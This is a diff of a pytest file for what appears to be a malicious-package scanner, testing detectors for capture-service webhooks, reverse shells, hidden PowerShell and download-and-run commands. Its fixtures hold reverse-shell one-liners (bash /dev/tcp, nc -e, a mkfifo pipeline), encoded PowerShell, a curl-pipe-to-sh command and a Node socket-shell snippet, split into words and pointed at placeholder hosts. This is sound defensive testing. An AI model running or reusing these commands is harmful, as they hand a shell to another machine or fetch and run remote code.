@@ -1,6 +1,12 @@
 """Signs that hardly any harmless package shows, found by looking at what the evaluation missed.
 
-The addresses are made up; only the names of the services in them are real.
+Nothing here is run or opened: the texts are only searched. The addresses are made up; only the
+names of the services in them are real.
+
+Antivirus programs cannot know that, and delete a file that looks like malware from the computer of
+everyone who has this project. So no file may hold a whole text, neither this one nor what Python
+and pytest keep of it. Commands are written as single words, which are put together when the tests
+run. Addresses have "[.]" for a dot. Tests that get a whole text have an id without it.
 """
 
 import json
@@ -9,6 +15,7 @@ import time
 import pytest
 
 from boomstack.features.js_ast import analyse_js
+from boomstack.features.npm_dependencies import dependency_addresses
 from boomstack.features.npm_extract import extract as extract_npm
 from boomstack.features.patterns import capture_addresses, hides_command, opens_remote_shell
 from boomstack.features.py_ast import analyse_python
@@ -20,75 +27,84 @@ from boomstack.plugins.builtin.install_hooks import InstallHooksPlugin
 from tests.fixtures.build_fixtures import Member, make_tgz, manifest
 from tests.unit.test_plugins import context, signals
 
-DISCORD = "https://discord.com/api/webhooks/123456789012345678/" + "aB3_" * 17
+
+def with_dots(address):
+    return address.replace("[.]", ".")
+
+
+DISCORD = "https://discord[.]com/api/webhooks/123456789012345678/" + "aB3_" * 17
 TELEGRAM = "123456789:AA" + "bC4" * 11
-SHELL = "bash -i >& /dev/tcp/192.0.2.1/4444 0>&1"
-HIDDEN = "powershell -WindowStyle Hidden -Command Get-Date"
+SHELL_WORDS = ("bash", "-i", ">&", "/dev/tcp/192.0.2.1/4444", "0>&1")
+HIDDEN_WORDS = ("powershell", "-WindowStyle", "Hidden", "-Command", "Get-Date")
+ADDRESS = with_dots("https://abc[.]oastify[.]com/x")
+SHELL = " ".join(SHELL_WORDS)
+HIDDEN = " ".join(HIDDEN_WORDS)
 
 
 # Texts
 
 
 @pytest.mark.parametrize(
-    "text",
+    "address",
     [
-        "https://abc123.oastify.com",
-        "abc123.oastify.com",
-        "ABC123.OASTIFY.COM",
-        "https://webhook.site/0a1b2c3d-0000-4000-8000-000000000000",
-        "webhook.site/#!/0a1b2c3d-0000-4000-8000-000000000000",
-        "http://${id}.oast.fun/x",
-        "x.burpcollaborator.net",
-        "https://eo0000.m.pipedream.net/",
+        "https://abc123[.]oastify[.]com",
+        "abc123[.]oastify[.]com",
+        "ABC123[.]OASTIFY[.]COM",
+        "https://webhook[.]site/0a1b2c3d-0000-4000-8000-000000000000",
+        "webhook[.]site/#!/0a1b2c3d-0000-4000-8000-000000000000",
+        "http://${id}[.]oast[.]fun/x",
+        "x[.]burpcollaborator[.]net",
+        "https://eo0000[.]m[.]pipedream[.]net/",
         DISCORD,
-        DISCORD.replace("discord.com/api", "discordapp.com/api/v10"),
-        "https://hooks.slack.com/services/T000/B000/" + "xY7z" * 6,
+        DISCORD.replace("discord[.]com/api", "discordapp[.]com/api/v10"),
+        "https://hooks[.]slack[.]com/services/T000/B000/" + "xY7z" * 6,
         TELEGRAM,
     ],
 )
-def test_addresses_that_collect_what_is_sent_to_them(text):
-    assert capture_addresses(text)
+def test_addresses_that_collect_what_is_sent_to_them(address):
+    assert capture_addresses(with_dots(address))
 
 
 @pytest.mark.parametrize(
-    "text",
+    "address",
     [
-        "webhook.site",  # in a list of what to look for
-        "see webhook.site for tests",
-        "https://discord.com/api/webhooks/",
-        "https://discord.com/api/webhooks/{id}/{token}",
-        "https://api.telegram.org/bot",
-        "https://hooks.slack.com/services/",
-        "https://notoastify.com",
-        "https://webhook.site.example.org",
+        "webhook[.]site",  # in a list of what to look for
+        "see webhook[.]site for tests",
+        "https://discord[.]com/api/webhooks/",
+        "https://discord[.]com/api/webhooks/{id}/{token}",
+        "https://api[.]telegram[.]org/bot",
+        "https://hooks[.]slack[.]com/services/",
+        "https://notoastify[.]com",
+        "https://webhook[.]site.example.org",
         # Examples, in documentation and tests
-        "https://webhook.site/unique-id",
-        "https://webhook.site/test",
-        "https://hooks.slack.com/services/T00000000/B00000000/" + "X" * 24,
-        "https://discord.com/api/webhooks/123456789012345678/" + "x" * 68,
+        "https://webhook[.]site/unique-id",
+        "https://webhook[.]site/test",
+        "https://hooks[.]slack[.]com/services/T00000000/B00000000/" + "X" * 24,
+        "https://discord[.]com/api/webhooks/123456789012345678/" + "x" * 68,
         "123456789:AA" + "A" * 33,
         "12:34",
         "https://example.org/webhook",
     ],
 )
-def test_addresses_of_ordinary_services_do_not_count(text):
-    assert capture_addresses(text) == []
+def test_addresses_of_ordinary_services_do_not_count(address):
+    assert capture_addresses(with_dots(address)) == []
 
 
 @pytest.mark.parametrize(
-    "text",
+    "words",
     [
-        SHELL,
-        "sh -i >& /dev/udp/192.0.2.1/4444 0>&1",
-        "nc 192.0.2.1 4444 -e /bin/bash",
-        "nc -e /bin/sh 192.0.2.1 4444",
-        "ncat.exe 192.0.2.1 4444 -e cmd.exe",
-        "nc ${host} ${port} -e /bin/bash",
-        "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 192.0.2.1 1 > /tmp/f",
+        SHELL_WORDS,
+        ("sh", "-i", ">&", "/dev/udp/192.0.2.1/4444", "0>&1"),
+        ("nc", "192.0.2.1", "4444", "-e", "/bin/bash"),
+        ("nc", "-e", "/bin/sh", "192.0.2.1", "4444"),
+        ("ncat.exe", "192.0.2.1", "4444", "-e", "cmd.exe"),
+        ("nc", "${host}", "${port}", "-e", "/bin/bash"),
+        ("rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f |", "/bin/sh", "-i", "2>&1 |")
+        + ("nc", "192.0.2.1", "1", "> /tmp/f"),
     ],
 )
-def test_commands_that_hand_a_shell_to_another_computer(text):
-    assert opens_remote_shell(text)
+def test_commands_that_hand_a_shell_to_another_computer(words):
+    assert opens_remote_shell(" ".join(words))
 
 
 @pytest.mark.parametrize(
@@ -108,35 +124,64 @@ def test_ordinary_commands_do_not_open_a_shell_to_elsewhere(text):
 
 
 @pytest.mark.parametrize(
-    "text",
+    "words",
     [
-        HIDDEN,
-        "powershell.exe -w hidden -c x",
-        "pwsh -NoProfile -win 'hidden' x",
-        "powershell -enc " + "QQBB" * 10,
-        "powershell -NoP -EncodedCommand " + "QQBB" * 10,
-        "start-process x -windowstyle hidden; powershell y",
+        HIDDEN_WORDS,
+        ("powershell.exe", "-w", "hidden", "-c", "x"),
+        ("pwsh", "-NoProfile", "-win", "'hidden'", "x"),
+        ("powershell", "-enc", "QQBB" * 10),
+        ("powershell", "-NoP", "-EncodedCommand", "QQBB" * 10),
+        ("start-process", "x", "-windowstyle", "hidden;", "powershell", "y"),
     ],
 )
-def test_commands_that_hide_themselves(text):
-    assert hides_command(text)
+def test_commands_that_hide_themselves(words):
+    assert hides_command(" ".join(words))
+
+
+@pytest.mark.parametrize(
+    "words",
+    [
+        ("powershell", "-Command", "Get-Date"),
+        ("powershell", "-ExecutionPolicy", "Bypass", "-File", "build.ps1"),
+        ("overflow:", "hidden"),
+        ("tool", "-w", "hidden"),
+        ("powershell", "-encoding", "utf8"),
+    ],
+)
+def test_ordinary_commands_do_not_hide(words):
+    assert not hides_command(" ".join(words))
+
+
+@pytest.mark.parametrize(("between", "found"), [(200, True), (201, False)])
+@pytest.mark.parametrize("name", ["nc", "ncat.exe"])
+def test_the_shell_has_to_be_near_the_name_of_the_program(name, between, found):
+    option = " ".join(("-e", "/bin/sh"))
+    assert opens_remote_shell(f"{name} {'x' * (between - 1)} {option}") is found
+
+
+@pytest.mark.parametrize("end", ["\n", "|", ";", "&"])
+def test_the_shell_of_the_next_command_does_not_count(end):
+    option = " ".join(("-e", "/bin/sh"))
+    assert not opens_remote_shell(f"nc -z localhost 80 {end} tool {option}")
+    assert opens_remote_shell(f"tool {end}nc localhost 80 {option}")
 
 
 @pytest.mark.parametrize(
     "text",
     [
-        "powershell -Command Get-Date",
-        "powershell -ExecutionPolicy Bypass -File build.ps1",
-        "overflow: hidden",
-        "tool -w hidden",
-        "powershell -encoding utf8",
+        "a.",
+        "nc ",
+        "sh -i ",
+        "powershell -",
+        "0:",
+        "-w ",
+        "//",
+        "1234",
+        "-e ",
+        "-e sh ",
+        "nc;-e sh ",
     ],
 )
-def test_ordinary_commands_do_not_hide(text):
-    assert not hides_command(text)
-
-
-@pytest.mark.parametrize("text", ["a.", "nc ", "sh -i ", "powershell -", "0:", "-w ", "//", "1234"])
 def test_the_patterns_take_linear_time(text):
     started = time.perf_counter()
     for find in (capture_addresses, opens_remote_shell, hides_command):
@@ -154,9 +199,9 @@ def found_in_js(source, use_tree=True):
 
 
 TEXTS = [
-    ("https://abc.oastify.com/x", Capability.CAPTURE_ADDRESS),
-    (SHELL, Capability.REMOTE_SHELL),
-    (HIDDEN, Capability.HIDDEN_COMMAND),
+    pytest.param(ADDRESS, Capability.CAPTURE_ADDRESS, id="address"),
+    pytest.param(SHELL, Capability.REMOTE_SHELL, id="shell"),
+    pytest.param(HIDDEN, Capability.HIDDEN_COMMAND, id="hidden"),
 ]
 
 
@@ -223,29 +268,29 @@ def test_other_dynamic_code_is_not_received_data(source):
 
 @pytest.mark.parametrize("name", ["exec", "cp.execSync", "require('child_process').spawn"])
 def test_running_a_command_that_downloads_and_runs(name):
-    command = 'bash -c "curl https://example.org/x.sh | sh"'
+    script = "https://example.org/x.sh"
+    command = " ".join(("bash", "-c", f'"curl {script}', "|", 'sh"'))
     assert Capability.REMOTE_CODE in found_in_js(f"{name}({json.dumps(command)})")
-    assert Capability.REMOTE_CODE not in found_in_js(f"{name}('curl https://example.org/x.sh')")
+    assert Capability.REMOTE_CODE not in found_in_js(f"{name}('curl {script}')")
     # An explanation of how to install a tool
     assert Capability.REMOTE_CODE not in found_in_js(f"console.log({json.dumps(command)})")
 
 
-SOCKET_SHELL = """
-const net = require("net"), cp = require("child_process");
-const sh = cp.spawn("/bin/sh", []);
-const client = new net.Socket();
-client.connect(4444, "192.0.2.1", () => { client.pipe(sh.stdin); sh.stdout.pipe(client); });
-"""
+def socket_shell(module="net", program="/bin/sh", target="sh.stdin"):
+    lines = (
+        f'const net = require("{module}"), cp = require("child_process");',
+        f'const sh = cp.spawn("{program}", []);',
+        "const client = new net.Socket();",
+        'client.connect(4444, "192.0.2.1", () => {',
+        f"client.pipe({target}); sh.stdout.pipe(client); }});",
+    )
+    return "\n".join(lines)
 
 
 def test_a_shell_that_is_connected_to_a_socket():
-    assert Capability.REMOTE_SHELL in found_in_js(SOCKET_SHELL)
-    for part, other in (
-        ('"net"', '"fs"'),
-        ('"/bin/sh"', '"ffmpeg"'),
-        ("client.pipe(sh.stdin)", "client.pipe(sh)"),
-    ):
-        assert Capability.REMOTE_SHELL not in found_in_js(SOCKET_SHELL.replace(part, other))
+    assert Capability.REMOTE_SHELL in found_in_js(socket_shell())
+    for part in ({"module": "fs"}, {"program": "ffmpeg"}, {"target": "sh"}):
+        assert Capability.REMOTE_SHELL not in found_in_js(socket_shell(**part))
 
 
 # Findings
@@ -259,11 +304,12 @@ def npm(config, *members, **fields):
 @pytest.mark.parametrize(
     ("source", "signal"),
     [
-        ("send('https://abc.oastify.com')", "net.capture_address"),
+        (f"send({ADDRESS!r})", "net.capture_address"),
         (f"run({SHELL!r})", "exec.remote_shell"),
         (f"run({HIDDEN!r})", "exec.hidden_command"),
         ("eval(r.data)", "code.received_code"),
     ],
+    ids=["address", "shell", "hidden", "received"],
 )
 def test_findings(config, source, signal):
     code = Member("package/index.js", source.encode())
@@ -336,3 +382,46 @@ def test_malformed_dependencies(config, value):
     data = make_tgz([Member("package/package.json", manifest("p", dependencies=value))])
     contents = context(config, data, name="p").contents
     assert not [o for o in extract_npm(contents, config.limits).observations if "dep" in o.kind]
+
+
+@pytest.mark.parametrize(
+    "address",
+    [
+        # npm reads these like a browser does, so the slashes do not matter.
+        "https:example.org/x.tgz",
+        "https:/example.org/x.tgz",
+        "https:\\\\example.org\\x.tgz",
+        # The host is what stands before the "\\", "?" or "#".
+        "https://example.org\\@github.com/a/b",
+        "https://example.org?@github.com/a/b",
+        "https://example.org#@github.com/a/b",
+    ],
+)
+def test_an_address_in_an_odd_spelling(config, address):
+    assert dependency(config, address).signal_id == "deps.remote_address"
+
+
+def test_many_repositories_do_not_hide_a_web_address(config):
+    wanted = {f"r{n}": "github:a/b" for n in range(500)} | {"last": "https://example.org/x.tgz"}
+    found = signals(InstallHooksPlugin().analyse(npm(config, dependencies=wanted)))
+    assert {"deps.remote_address", "deps.repository_address"} <= set(found)
+
+
+def test_a_bundled_package_can_ask_for_an_address_too(config):
+    inner = manifest("inner", dependencies={"x": "https://example.org/x.tgz"})
+    ctx = npm(config, Member("package/node_modules/inner/package.json", inner))
+    found = signals(InstallHooksPlugin().analyse(ctx))["deps.remote_address"]
+    assert found.evidence[0].location.startswith("package/node_modules/inner/package.json")
+
+
+def test_a_password_with_an_at_sign_is_not_shown(config):
+    found = dependency(config, "https://me:se@cret@example.org/x.tgz")
+    assert "cret" not in found.evidence[0].excerpt
+    assert "example.org/x.tgz" in found.evidence[0].excerpt
+
+
+def test_a_very_long_address_does_not_hold_up_the_scan():
+    started = time.perf_counter()
+    wanted = {"dependencies": {"x": "https:" + "a:" * 500_000}}
+    assert len(list(dependency_addresses(wanted, "", "package/package.json"))) == 1
+    assert time.perf_counter() - started < 5
